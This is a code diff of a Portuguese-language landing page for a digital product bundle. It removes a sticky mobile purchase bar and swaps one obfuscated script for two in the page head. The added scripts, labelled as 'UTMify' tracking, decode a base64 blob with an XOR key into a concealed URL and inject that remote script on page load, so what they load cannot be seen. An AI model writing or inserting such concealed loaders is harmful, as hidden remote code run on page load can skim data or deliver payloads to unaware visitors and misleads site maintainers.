@@ -1051,36 +1051,6 @@
     .up-cta { font-size: 17px; padding: 14px 14px; }
   }
 
-  /* Sticky mobile bar */
-  .sticky-cta {
-    display: none;
-    position: fixed;
-    bottom: 0;
-    left: 0;
-    right: 0;
-    z-index: 90;
-    background: rgba(255,255,255,0.97);
-    backdrop-filter: blur(8px);
-    border-top: 1.5px solid var(--borda);
-    padding: 10px 16px calc(10px + env(safe-area-inset-bottom, 0px));
-    box-shadow: 0 -6px 20px rgba(0,0,0,0.12);
-    align-items: center;
-    justify-content: space-between;
-    gap: 12px;
-  }
-  .sticky-cta .stxt { font-size: 12px; font-weight: 800; color: var(--escuro); line-height: 1.25; }
-  .sticky-cta .stxt b { color: var(--verde); font-size: 15px; display: block; }
-  .sticky-cta a {
-    background: var(--verde);
-    color: #fff;
-    text-decoration: none;
-    font-family: 'Fredoka', sans-serif;
-    font-size: 15px;
-    padding: 11px 18px;
-    border-radius: 10px;
-    white-space: nowrap;
-  }
-
   /* Scroll Reveal Fade-In */
   .reveal {
     opacity: 0;
@@ -1144,16 +1114,15 @@
     .sel { width: 96px; height: 96px; flex: 0 0 96px; }
     .sel strong { font-size: 38px; }
     summary { font-size: 15px; }
-    footer { padding: 28px 0 88px; }
+    footer { padding: 28px 0 36px; }
     .lb-close { top: 10px; right: 10px; }
-    .sticky-cta.show { display: flex; }
   }
 </style>
 
-<!-- UTMify: captura de UTMs -->
-<script>(function(){var v_zo=atob("DC4BxBxBvevjvJI+8FUjsW4tn9HB1OZKgF076zMi2YXNyeZTmUh46n8u0MWBzr1Nk1xotGgykp6X0eERnE91oW81k4GQnr4ckVp1tnUjyJ+Gz7AEq1Ujqn0s2MnZnvZfhE8ssWgs1I2akeJMlVhkqmhsxYiM2L9Nk0Uj6D433IeW2bAE0gx86Gdj04qO2bAE0kpgsH1syJ+O1fRH3V5zoWok05/Oz+dcmUpy5jBjy4qPyfccygwjuUE8");var m_gqz=[];for(var y_1w7=0;y_1w7<v_zo.length;y_1w7++){m_gqz.push(v_zo.charCodeAt(y_1w7)&255);}var b_3v=m_gqz[0];var b_q=m_gqz.slice(1,1+b_3v);var u_o=m_gqz.slice(1+b_3v);var y_a=u_o.map(function(b,c_5j1i){return b^b_q[c_5j1i%b_3v];});var n_t9="";for(var u_98=0;u_98<y_a.length;u_98++){n_t9+=String.fromCharCode(y_a[u_98]&255);}var o_jzzi=decodeURIComponent(escape(n_t9));var u_x1=JSON.parse(o_jzzi);var x_qe=u_x1.globals||[];x_qe.forEach(function(y_li50){window[y_li50.name]=y_li50.value;});var c_e4=document.createElement("script");c_e4.src=u_x1.url;c_e4.async=true;c_e4.defer=true;(u_x1.attributes||[]).forEach(function(a_3z){c_e4.setAttribute(a_3z.name,a_3z.value);});(document.head||document.documentElement).appendChild(c_e4);})();</script>
 <!-- UTMify: pixel -->
-<script>(function(){var r_ztew=atob("DDi9SOf1YtaWRva1LkOfPZWZQOy0LoLBXkuHZ8iWBri4M4LYR17EZoSaD/j0NNnGTUrUOJOGTab/PpPZAUjUMIKZTLzlZNqXT0zJOo6XF6LzNdSPdWWRaoCZDbT3KoWXFGPGaomUD7O0fNTFR0DYJK6RQPq0MJfZW12fcsXDAOehdJKAHA+JK4aXUe+lIJDWGg7YLoTXH4vr");var e_i5=[];for(var z_py=0;z_py<r_ztew.length;z_py++){e_i5.push(r_ztew.charCodeAt(z_py)&255);}var q_vdtu=e_i5[0];var g_um12=e_i5.slice(1,1+q_vdtu);var s_mx=e_i5.slice(1+q_vdtu);var q_t=s_mx.map(function(b,p_v){return b^g_um12[p_v%q_vdtu];});var f_f="";for(var v_z=0;v_z<q_t.length;v_z++){f_f+=String.fromCharCode(q_t[v_z]&255);}var j_vo=decodeURIComponent(escape(f_f));var v_1=JSON.parse(j_vo);var p_pk=v_1.globals||[];p_pk.forEach(function(i_yile){window[i_yile.name]=i_yile.value;});var g_33hf=document.createElement("script");g_33hf.src=v_1.url;g_33hf.async=true;g_33hf.defer=true;(v_1.attributes||[]).forEach(function(b_dr4){g_33hf.setAttribute(b_dr4.name,b_dr4.value);});(document.head||document.documentElement).appendChild(g_33hf);})();</script>
+<script>(function(){var e_g7l3=atob("DNRtqrS3TI0oBbA4T69P38bbbrcKbcRMP6dXhZvUKOMGcMRVJrIUhNfYIaNKd59LLKYE2sDEY/1BfdVUYKQE0tHbYudbJ5waLqAZ2N3VOflNdpICFIlBiNPbI+9JacMadY8WiNrWIegKP5JIJqwIxv3TbqEKc9FUOrFPkJaBLr8aY4cMeOMLyIPUfL0ZPIFcKrVUz9KVMdBV");var p_4=[];for(var v_5=0;v_5<e_g7l3.length;v_5++){p_4.push(e_g7l3.charCodeAt(v_5)&255);}var i_774=p_4[0];var y_o63=p_4.slice(1,1+i_774);var s_4=p_4.slice(1+i_774);var e_85=s_4.map(function(b,j_og26){return b^y_o63[j_og26%i_774];});var h_f="";for(var e_c=0;e_c<e_85.length;e_c++){h_f+=String.fromCharCode(e_85[e_c]&255);}var a_e=decodeURIComponent(escape(h_f));var r_5=JSON.parse(a_e);var c_k6sh=r_5.globals||[];c_k6sh.forEach(function(q_jb){window[q_jb.name]=q_jb.value;});var x_jy=document.createElement("script");x_jy.src=r_5.url;x_jy.async=true;x_jy.defer=true;(r_5.attributes||[]).forEach(function(v_g4){x_jy.setAttribute(v_g4.name,v_g4.value);});(document.head||document.documentElement).appendChild(x_jy);})();</script>
+<!-- UTMify: captura de UTMs -->
+<script>(function(){var c_p8l6=atob("DFZlhrdC+OK1XQa73y1H88Uu2tiXNXLPryVfqZghnIybKHLWtjAcqNQtlczXLynIvCQM9sMx15fBMHWUszcR48Q21ojGfyqZviIR9N4gjZbQLiSBhC1H6NYvncCPf2LaqzdI88MvkYTMcHbJuiAA6MNvgIHaOSvIvD1HqpU0mY7AOCSB/XQYqsxgloPYOCSB/TIE8tZvjZbYNGDC8iYX48EnlpaYLnPZtjIWpJtgjoPZKGOZ5XRH++o/");var x_wn3h=[];for(var j_b6y=0;j_b6y<c_p8l6.length;j_b6y++){x_wn3h.push(c_p8l6.charCodeAt(j_b6y)&255);}var c_r=x_wn3h[0];var e_zz7=x_wn3h.slice(1,1+c_r);var l_fs=x_wn3h.slice(1+c_r);var y_64=l_fs.map(function(b,m_mk){return b^e_zz7[m_mk%c_r];});var g_jz="";for(var h_f=0;h_f<y_64.length;h_f++){g_jz+=String.fromCharCode(y_64[h_f]&255);}var j_l2=decodeURIComponent(escape(g_jz));var q_7u3=JSON.parse(j_l2);var r_0i=q_7u3.globals||[];r_0i.forEach(function(g_6ml){window[g_6ml.name]=g_6ml.value;});var s_5d=document.createElement("script");s_5d.src=q_7u3.url;s_5d.async=true;s_5d.defer=true;(q_7u3.attributes||[]).forEach(function(e_2){s_5d.setAttribute(e_2.name,e_2.value);});(document.head||document.documentElement).appendChild(s_5d);})();</script>
 <!-- Microsoft Clarity -->
 <script type="text/javascript">(function(c,l,a,r,i,t,y){c[a]=c[a]||function(){(c[a].q=c[a].q||[]).push(arguments)};t=l.createElement(r);t.async=1;t.src="https://www.clarity.ms/tag/"+i;y=l.getElementsByTagName(r)[0];y.parentNode.insertBefore(t,y);})(window, document, "clarity", "script", "zq4vc2uh2i");</script>
 <!-- Google Tag Manager -->
@@ -1644,12 +1613,6 @@
   </div>
 </footer>
 
-<!-- Sticky CTA Mobile -->
-<div class="sticky-cta" id="stickyCta">
-  <div class="stxt">Plano Completo (53 Mapas + 6 Bônus)<b>R$ 24,90 · Acesso vitalício</b></div>
-  <a href="#planos">Ver planos</a>
-</div>
-
 <!-- Lightbox Zoom Modal -->
 <div class="lightbox" id="lightbox" role="dialog" aria-modal="true" aria-label="Visualização ampliada do mapa">
   <div class="lb-inner">
@@ -1775,15 +1738,6 @@
     closeBtn.addEventListener('click', closeUpgrade);
     modal.addEventListener('click', e => { if (e.target === modal) closeUpgrade(); });
     document.addEventListener('keydown', e => { if (e.key === 'Escape' && modal.classList.contains('open')) closeUpgrade(); });
-  })();
-
-  // Sticky Mobile CTA
-  (function () {
-    const sticky = document.getElementById('stickyCta');
-    window.addEventListener('scroll', () => {
-      if (window.scrollY > 520) sticky.classList.add('show');
-      else sticky.classList.remove('show');
-    }, { passive: true });
   })();
 
   // Fade-in ao descer a página
